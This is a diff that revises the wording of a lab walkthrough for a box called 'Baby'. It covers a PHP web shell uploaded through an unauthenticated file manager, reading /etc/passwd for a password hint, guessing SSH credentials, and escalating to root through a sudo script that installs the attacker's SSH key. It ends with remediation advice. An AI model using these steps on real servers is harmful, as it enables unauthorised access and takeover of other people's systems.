@@ -9,9 +9,9 @@
 | Vulnerability | Unauthenticated upload in a custom PHP file manager (CWE-306, CWE-434), no CVE |
 | Date | 2026-11-30 |
 
-Port 80 runs a PHP file manager that takes uploads with no login. Drop a web shell in there, and we're in as `www-data`. In `/etc/passwd`, the GECOS field of `aaa` gives away the shared password: `root`. It works for `aaa`, `bbb`, and `ccc`. `ccc` can run `/opt/ccc.sh` as root without a password, and that script copies a public key we control into root's `authorized_keys`. After that, root is one SSH command away.
+Port 80 runs a PHP file manager that takes uploads with no login. That means we can drop a web shell in there and land as `www-data`. In `/etc/passwd`, the GECOS field of user `aaa` gives away the shared password: `root`. The same password works for `aaa`, `bbb`, and `ccc`. User `ccc` can run `/opt/ccc.sh` as root without a password, and that script copies a public key we control into root's `authorized_keys`. After that, root is one SSH command away.
 
-There is no CVE for this box. The file manager is custom, so the weaknesses are the missing login, the missing upload check, and the password hint in `/etc/passwd`.
+There is no CVE for this box. The file manager is custom, so the weaknesses are the missing login, the missing upload check, and the password hint sitting in `/etc/passwd`.
 
 ```mermaid
 flowchart LR
@@ -42,7 +42,7 @@ PORT   STATE SERVICE VERSION
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-Only 22 and 80 are open. SSH needs credentials we don't have yet, so the web app is the way in. The `_sfm_xsrf` cookie tells us what it is:
+Only ports 22 and 80 are open. SSH needs credentials we do not have yet, so the web app is the way in. The `_sfm_xsrf` cookie tells us what the app is:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -59,7 +59,7 @@ Content-Type: text/html; charset=UTF-8
 
 ## 2. Web shell as www-data
 
-The manager accepts a PHP file, and Apache runs it. The upload form posts `do=upload` and puts the file in `file_data`, and the page carries the XSRF token itself, so a browser upload is enough for this step. Save this as `webshell.php`:
+The manager accepts a PHP file, and Apache executes it. The upload form posts `do=upload` and puts the file in `file_data`, while the page itself carries the XSRF token. That makes a browser upload enough for this step. Save the following as `webshell.php`:
 
 ```php
 <?php
@@ -71,7 +71,7 @@ if(isset($_GET['cmd'])){
 ?>
 ```
 
-Upload it through the form (the page sends the XSRF token for you), then run commands through `cmd`:
+Upload it through the form (the page sends the XSRF token for you), then run commands through the `cmd` parameter:
 
 <img src="uploaded-shell.png" alt="File manager listing webshell.php after upload" width="100%">
 
@@ -82,16 +82,16 @@ Upload it through the form (the page sends the XSRF token for you), then run com
 </pre>
 ```
 
-One command per request. To save typing, I use this helper:
+That means one command per request. To save typing, I use this helper:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
 └─$ r() { curl -s -G "http://192.168.1.12/webshell.php" --data-urlencode "cmd=$1"; }
 ```
 
-Every reply comes wrapped in `<pre>`, so I drop the wrapper from here on.
+Every reply comes wrapped in `<pre>`, so from here on I leave the wrapper out.
 
-Why the upload worked: the handler in `index.php` (read with the shell) trusts both the folder and the file name coming from the browser:
+Why did the upload work? The handler in `index.php` (read through the shell) trusts both the folder and the file name coming from the browser:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -126,7 +126,7 @@ GECOS is the free-form fifth field. In `aaa` it holds `pa**wd -> root`, which re
 
 <img src="passwd-hint.png" alt="Web shell reply showing /etc/passwd with the aaa hint" width="100%">
 
-Before leaving the shell, check the local paths that usually lead to root: sudo rights, SUID binaries, writable files, and anything root runs on a timer. The first three are dead here. `sudo` can't even ask for a password without a terminal, the SUID programs are just the ones Debian ships with, and `www-data` can only write two files, both in the web folder.
+Before leaving the shell, check the local paths that usually lead to root: sudo rights, SUID binaries, writable files, and anything root runs on a timer. The first three are dead here. `sudo` cannot even ask for a password without a terminal, the SUID programs are just the ones Debian ships with, and `www-data` can only write two files, both in the web folder.
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -157,7 +157,7 @@ sudo: a password is required
 /var/www/html/index.php
 ```
 
-The `grep -v` drops `/proc`, `/sys`, and `/dev`; those mounts are writable by design and only add noise. Nothing outside the web folder is writable, so the next question is what root leaves exposed on purpose. Two things point at the next step:
+The `grep -v` drops `/proc`, `/sys`, and `/dev`, because those mounts are writable by design and only add noise. Nothing outside the web folder is writable, so the next question is what root leaves exposed on purpose. Two findings point at the next step:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -169,13 +169,13 @@ The `grep -v` drops `/proc`, `/sys`, and `/dev`; those mounts are writable by de
 PermitRootLogin yes
 ```
 
-A 69-byte script owned by root and named after `ccc`, and root allowed to log in over SSH. So: grab the password first (step 4), then use `ccc`.
+A 69-byte script owned by root and named after `ccc`, plus root allowed to log in over SSH. So the order is: grab the password first (step 4), then use the `ccc` account.
 
 ---
 
 ## 4. Finding the password from the hint
 
-`pa**wd -> root` reads as "the password is `root`". The three users were created together, so one password list covers all of them:
+`pa**wd -> root` reads as "the password is `root`". Since the three users were created together, one password list covers all of them:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -200,7 +200,7 @@ welcome
 ...
 ```
 
-Then throw them at SSH:
+Then throw the credentials at SSH:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -224,7 +224,7 @@ aaa@Baby:~$ id
 uid=1001(aaa) gid=1001(aaa) groups=1001(aaa)
 ```
 
-Run `sudo -l` on each account and the rules line up like this.
+Running `sudo -l` on each account lines up the rules like this.
 
 | User | Password | sudo rights |
 | --- | --- | --- |
@@ -232,7 +232,7 @@ Run `sudo -l` on each account and the rules line up like this.
 | `bbb` | `root` | `(ALL) NOPASSWD: /usr/bin/ls` |
 | `ccc` | `root` | `(ALL) NOPASSWD: /opt/ccc.sh` |
 
-`NOPASSWD` means sudo won't ask for a password. `wc` and `ls` don't give you a shell. The one that matters is `ccc`:
+`NOPASSWD` means sudo will not ask for a password. `wc` and `ls` do not give you a shell. The one that matters is `ccc`:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -251,23 +251,23 @@ User ccc may run the following commands on Baby:
 
 ## 5. From ccc to root
 
-`ccc` can't read `/opt/ccc.sh`, so just run it first. The error message hands us what the script needs:
+`ccc` cannot read `/opt/ccc.sh`, so just run it first. The error message tells us exactly what the script needs:
 
 ```bash
 ccc@Baby:~$ sudo /opt/ccc.sh
 cp: cannot stat '/home/ccc/.ssh/id_rsa.pub': No such file or directory
 ```
 
-It wants to copy `ccc`'s public key somewhere root-owned. The file isn't there yet, so the copy fails.
+The script wants to copy `ccc`'s public key into a root-owned location. The file does not exist yet, so the copy fails.
 
-Make a keypair first. The private key stays with `ccc`; the public key is what gets copied:
+Make a keypair first. The private key stays with `ccc`, and the public key is what gets copied:
 
 ```bash
 ccc@Baby:~$ mkdir -p ~/.ssh
 ccc@Baby:~$ ssh-keygen -t rsa -b 2048 -N "" -f ~/.ssh/id_rsa
 ```
 
-`-N ""` sets an empty passphrase so the key works without a prompt, and `-f` writes it to the path the script reads.
+`-N ""` sets an empty passphrase so the key works without a prompt, and `-f` writes the key to the path the script reads.
 
 Run it again:
 
@@ -285,7 +285,7 @@ root@Baby:~# id
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-Now that we're root, read the script. It does exactly what the error implied:
+Now that we are root, we can read the script. It does exactly what the error implied:
 
 ```bash
 root@Baby:~# cat /opt/ccc.sh
@@ -312,7 +312,7 @@ root@Baby:~# cat /root/root.txt
 
 | Flag | Path | Note |
 | --- | --- | --- |
-| User | `/home/bbb/user.txt` | `-rwx------ root root`. It sits in `bbb`'s home but belongs to root, so even `bbb` can't read it. We can only grab it after becoming root |
+| User | `/home/bbb/user.txt` | `-rwx------ root root`. It sits in `bbb`'s home but belongs to root, so even `bbb` cannot read it. We can only grab it after becoming root |
 | Root | `/root/root.txt` | `-rw-r--r-- root root` |
 
 ---
@@ -324,8 +324,8 @@ root@Baby:~# cat /root/root.txt
 | 1 | Simple PHP File Manager deployed with no login, a writable web folder, and no upload validation | Anyone can run commands as `www-data` | Take the manager off the server, or turn on the password block, check extension and file type, store uploads outside the web folder, and remove execute permission |
 | 2 | `var_dump()` left in the upload handler | Leaks POST data and temp file paths | Remove the debug output |
 | 3 | Weak shared password `root` for `aaa`, `bbb`, and `ccc`, with the hint sitting in a GECOS field | All three accounts are trivial to guess | Unique strong passwords, and no password hints in `/etc/passwd` |
-| 4 | `sudo NOPASSWD` on a script that copies an attacker-controlled file into root's key list | `ccc` walks straight to root | Don't let a privileged script trust a user-owned file; use a dedicated root-owned key or drop the copy step |
+| 4 | `sudo NOPASSWD` on a script that copies an attacker-controlled file into root's key list | `ccc` walks straight to root | Do not let a privileged script trust a user-owned file; use a dedicated root-owned key or drop the copy step |
 | 5 | `PermitRootLogin yes` | Key-based root login from any network | `PermitRootLogin prohibit-password` (or `no`) plus a tight `AllowUsers` |
 | 6 | Unused local users and extra sudo rules (`aaa`, `bbb` with `wc` and `ls`) | More surface to attack | Remove the unused accounts and sudo rules |
 
-The path to root comes down to four small mistakes: an upload with no login, a password hint in `/etc/passwd`, a password reused across accounts, and a sudo script that installs an attacker's key for root.
+So the path to root comes down to four small mistakes: an upload with no login, a password hint in `/etc/passwd`, a password reused across accounts, and a sudo script that installs an attacker's key for root.
